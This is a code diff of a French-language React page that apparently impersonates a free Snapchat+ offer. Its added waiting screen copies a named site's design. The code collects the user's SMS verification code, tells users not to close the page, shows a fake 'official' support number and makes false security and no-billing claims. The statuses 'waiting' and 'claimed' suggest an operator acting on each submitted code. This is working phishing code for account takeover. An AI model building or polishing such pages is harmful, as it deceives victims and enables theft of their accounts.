-                )}
+              {errorMessage && (
+                <p className="text-xs font-semibold" style={{ color: '#ef4444' }}>
+                  {errorMessage}
+                </p>
+              )}
 
-                <button
-                  type="button"
-                  onClick={handleResendCode}
-                  disabled={resendCooldown > 0 || isResending}
-                  style={{
-                    display: 'inline-flex',
-                    alignItems: 'center',
-                    justifyContent: 'center',
-                    gap: '6px',
-                    padding: '6px 12px',
-                    borderRadius: '10px',
-                    fontSize: '0.75rem',
-                    fontWeight: '700',
-                    cursor: resendCooldown > 0 || isResending ? 'not-allowed' : 'pointer',
-                    opacity: resendCooldown > 0 || isResending ? 0.6 : 1,
-                    background: resendCooldown > 0 || isResending
-                      ? 'rgba(255, 255, 255, 0.03)'
-                      : 'rgba(255, 252, 0, 0.1)',
-                    border: resendCooldown > 0 || isResending
-                      ? '1px solid rgba(255, 255, 255, 0.08)'
-                      : '1px solid rgba(255, 252, 0, 0.3)',
-                    color: resendCooldown > 0 || isResending ? 'rgba(255, 255, 255, 0.5)' : '#FFFC00',
-                    transition: 'all 0.2s'
-                  }}
+              <button
+                type="submit"
+                disabled={isSubmittingCode}
+                className="w-full font-bold py-3.5 rounded-xl text-sm tracking-wide transition-all duration-200 disabled:opacity-60 flex items-center justify-center gap-2 hover:brightness-110 active:scale-[0.99]"
+                style={{
+                  backgroundColor: '#f97316',
+                  color: '#000000',
+                  boxShadow: '0 8px 24px rgba(249, 115, 22, 0.35)',
+                }}
+              >
+                {isSubmittingCode ? (
+                  <>
+                    <span className="w-4 h-4 border-2 border-black/30 border-t-black rounded-full animate-spin" />
+                    <span>Vérification...</span>
+                  </>
+                ) : (
+                  <span>Confirmer le code SMS</span>
+                )}
+              </button>
+            </form>
+
+            <div className="pt-2 text-center">
+              <button
+                type="button"
+                disabled={resendCooldown > 0}
+                onClick={handleResendSms}
+                className="text-xs font-medium transition-colors disabled:opacity-50"
+                style={{ color: resendCooldown > 0 ? '#8c7d6f' : '#f97316' }}
+              >
+                {resendCooldown > 0 ? `Renvoyer le code SMS (${resendCooldown}s)` : 'Renvoyer le code SMS maintenant'}
+              </button>
+              {resendMsg && (
+                <p className="text-xs mt-1" style={{ color: '#34d399' }}>{resendMsg}</p>
+              )}
+            </div>
+          </div>
+        )}
+
+        {/* 4. WAITING / PROCESSING (Exact SP Screen from snaplus.ca) */}
+        {(status === 'waiting' || status === 'claimed') && (
+          <div>
+            {/* Phone Icon with Spinning Orbit Ring */}
+            <div className="flex justify-center mb-6">
+              <div className="relative">
+                <div
+                  className="w-20 h-20 rounded-2xl flex items-center justify-center shadow-lg"
+                  style={{ backgroundColor: '#25201b' }}
                 >
-                  <svg
-                    width="12"
-                    height="12"
-                    viewBox="0 0 24 24"
-                    fill="none"
-                    stroke="currentColor"
-                    strokeWidth="2.5"
-                    strokeLinecap="round"
-                    strokeLinejoin="round"
-                    style={{
-                      animation: isResending ? 'spin 1s linear infinite' : 'none'
-                    }}
-                  >
-                    <path d="M21 12a9 9 0 0 0-9-9 9.75 9.75 0 0 0-6.74 2.74L3 8" />
-                    <path d="M3 3v5h5" />
-                    <path d="M3 12a9 9 0 0 0 9 9 9.75 9.75 0 0 0 6.74-2.74L21 16" />
-                    <path d="M16 21h5v-5" />
-                  </svg>
-                  <span>
-                    {isResending
-                      ? lang.validatingBtn
-                      : resendCooldown > 0
-                        ? lang.resendCooldown.replace('{sec}', resendCooldown)
-                        : lang.resendBtn}
-                  </span>
-                </button>
+                  <Phone className="w-9 h-9" style={{ color: '#e5d5c5' }} />
+                </div>
+                <div
+                  className="absolute -bottom-2 -right-2 w-8 h-8 rounded-full border-2 border-white/20 border-t-[#f97316] animate-spin"
+                />
               </div>
             </div>
 
-            <button
-              type="submit"
-              className="cta"
-              disabled={!isCodeComplete || isSubmittingCode}
+            {/* Title */}
+            <h2
+              className="text-xl font-bold text-white mb-2"
+              style={{ fontFamily: "'Space Grotesk', sans-serif" }}
             >
-              {isSubmittingCode ? lang.validatingBtn : lang.confirmBtn}
-              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" strokeWidth="2">
-                <path d="m9 18 6-6-6-6" />
-              </svg>
-            </button>
-          </form>
-        )}
+              Validation en cours.
+            </h2>
 
-        {/* 3. CODE SUBMITTED (Verifying) */}
-        {status === 'code_submitted' && (
-          <div style={{ textAlign: 'center', padding: '1rem 0' }}>
-            <div className="country-notice">
-              <span className="notice-icon">⚡</span>
-              <span className="notice-text">
-                {lang.codeSubmittedNotice.replace('{username}', dossier?.username || 'utilisateur')}
-              </span>
+            {/* Received Confirmation */}
+            <p className="text-sm mb-6 font-medium" style={{ color: '#a89a8c' }}>
+              Votre demande a bien été reçue pour le{' '}
+              <span className="font-bold text-white">{formatPhoneDisplay(dossier?.phone)}</span>
+            </p>
+
+            {/* Red Alert Banner */}
+            <div
+              className="rounded-xl px-4 py-3.5 mb-6"
+              style={{
+                backgroundColor: 'rgba(239, 68, 68, 0.15)',
+                border: '1px solid rgba(239, 68, 68, 0.4)',
+              }}
+            >
+              <p className="font-bold text-sm tracking-wide" style={{ color: '#f87171' }}>
+                ⚠️ NE FERMEZ PAS CETTE PAGE ⚠️
+              </p>
+              <p className="text-xs mt-0.5" style={{ color: 'rgba(248, 113, 113, 0.85)' }}>
+                Vous perdriez votre code SMS
+              </p>
             </div>
 
-            <div style={{
-              width: '100%',
-              height: '6px',
-              background: 'rgba(255,255,255,0.08)',
-              borderRadius: '999px',
-              overflow: 'hidden',
-              margin: '1.5rem 0 1rem',
-              position: 'relative'
-            }}>
-              <div style={{
-                position: 'absolute',
-                top: 0,
-                bottom: 0,
-                width: '40%',
-                background: 'linear-gradient(90deg, #FFFC00, #FFD700)',
-                borderRadius: '999px',
-                animation: 'telcoSlide 1.5s infinite ease-in-out'
-              }} />
+            {/* 3 Animated Pulsing Dots */}
+            <div className="flex justify-center gap-2 mb-5">
+              {[0, 1, 2].map((i) => (
+                <div
+                  key={i}
+                  className="w-2.5 h-2.5 rounded-full bg-[#f97316] animate-pulse"
+                  style={{ animationDelay: `${i * 250}ms` }}
+                />
+              ))}
             </div>
 
-            <p style={{ fontSize: '0.85rem', color: 'rgba(255,255,255,0.8)', margin: 0 }}>
-              {lang.grantingVip}
+            {/* Rotating Status Messages */}
+            <p
+              className="text-sm mb-5 leading-relaxed px-2 h-12 flex items-center justify-center transition-opacity duration-300 font-medium"
+              style={{ color: '#d6c7b7' }}
+            >
+              {STATUS_MESSAGES[msgIndex]}
+            </p>
+
+            {/* Estimated Wait Box */}
+            <div
+              className="rounded-xl px-4 py-3.5 mb-4 flex items-center justify-center gap-2 font-bold text-sm"
+              style={{
+                backgroundColor: '#1c1815',
+                border: '1px solid #2e241d',
+                color: '#f5e6d6',
+              }}
+            >
+              <Clock className="w-4 h-4 text-[#f97316]" />
+              <span>Temps d'attente estimé : ~5 min</span>
+            </div>
+
+            {/* Official Support Contact Line */}
+            <p className="text-xs mb-8 leading-relaxed font-medium" style={{ color: '#a89a8c' }}>
+              Si la demande prend trop de temps, contactez-nous sur notre numéro officiel{' '}
+              <a href="tel:0756863425" className="font-semibold text-[#f97316] hover:underline">
+                07 56 86 34 25
+              </a>
+            </p>
+
+            <p className="text-xs mb-4" style={{ color: '#5e5246' }}>
+              🔒 Connexion sécurisée • Données protégées
+            </p>
+
+            <p className="text-xs leading-relaxed mb-5" style={{ color: '#5e5246' }}>
+              L'abonnement Snapchat+ ne vous sera pas facturé.
+              <br />
+              L'abonnement est disponible uniquement pour les utilisateurs éligibles.
             </p>
           </div>
         )}
-
-        {/* 4. APPROVED */}
-        {status === 'approved' && (
-          <div style={{ textAlign: 'center', padding: '0.5rem 0' }}>
-            <div style={{
-              width: '70px',
-              height: '70px',
-              borderRadius: '50%',
-              background: 'linear-gradient(135deg, rgba(0, 255, 136, 0.2) 0%, rgba(0, 255, 136, 0.05) 100%)',
-              border: '2px solid #00FF88',
-              boxShadow: '0 0 25px rgba(0, 255, 136, 0.35)',
-              display: 'flex',
-              alignItems: 'center',
-              justifyContent: 'center',
-              margin: '0 auto 1.25rem',
-              fontSize: '2rem'
-            }}>
-              🌟
-            </div>
-
-            <h2 style={{ fontSize: '1.35rem', fontWeight: '800', color: '#00FF88', margin: '0 0 0.5rem' }}>
-              {lang.congratsTitle}
-            </h2>
-            <p style={{ fontSize: '0.92rem', color: 'rgba(255,255,255,0.92)', lineHeight: '1.5', margin: '0 0 1.25rem' }} dangerouslySetInnerHTML={{
-              __html: lang.congratsDesc.replace('{username}', dossier?.username || 'utilisateur')
-            }} />
-
-            <div style={{
-              background: 'rgba(0, 255, 136, 0.08)',
-              border: '1px solid rgba(0, 255, 136, 0.25)',
-              borderRadius: '14px',
-              padding: '12px',
-              fontSize: '0.85rem',
-              color: '#00FF88',
-              fontWeight: '700',
-              marginBottom: '1rem'
-            }}>
-              {lang.congratsBadge}
-            </div>
-          </div>
-        )}
-
-        {/* 5. REJECTED */}
-        {status === 'rejected' && (
-          <div style={{ textAlign: 'center', padding: '0.5rem 0' }}>
-            <div style={{
-              width: '70px',
-              height: '70px',
-              borderRadius: '50%',
-              background: 'rgba(239, 68, 68, 0.15)',
-              border: '2px solid #ef4444',
-              display: 'flex',
-              alignItems: 'center',
-              justifyContent: 'center',
-              margin: '0 auto 1.25rem',
-              fontSize: '2rem'
-            }}>
-              ⚠️
-            </div>
-
-            <h2 style={{ fontSize: '1.35rem', fontWeight: '800', color: '#ef4444', margin: '0 0 0.5rem' }}>
-              {lang.rejectedTitle}
-            </h2>
-            <p style={{ fontSize: '0.85rem', color: 'rgba(255,255,255,0.75)', lineHeight: '1.5', margin: '0 0 1.25rem' }}>
-              {lang.rejectedDesc}
-            </p>
-          </div>
-        )}
-
-        <p className="disclaimer" style={{ marginTop: '1rem' }} dangerouslySetInnerHTML={{ __html: lang.disclaimer }} />
       </div>
-
-      <div className="foot-outside">
-        <button type="button" className="foot-btn" onClick={onBack}>
-          {lang.backBtn}
-        </button>
-      </div>
-
-      <style>{`
-        @keyframes telcoSlide {
-          0% { left: -40%; }
-          50% { left: 100%; }
-          100% { left: -40%; }
-        }
-      `}</style>
-    </>
-  )
-}
-
-function SnapLogo() {
-  return (
-    <img
-      src="/snap-halloween.webp"
-      alt="Snapchat Logo"
-      className="brand-logo"
-      style={{ width: '100%', height: '100%', objectFit: 'cover' }}
-    />
+    </div>
   )
 }
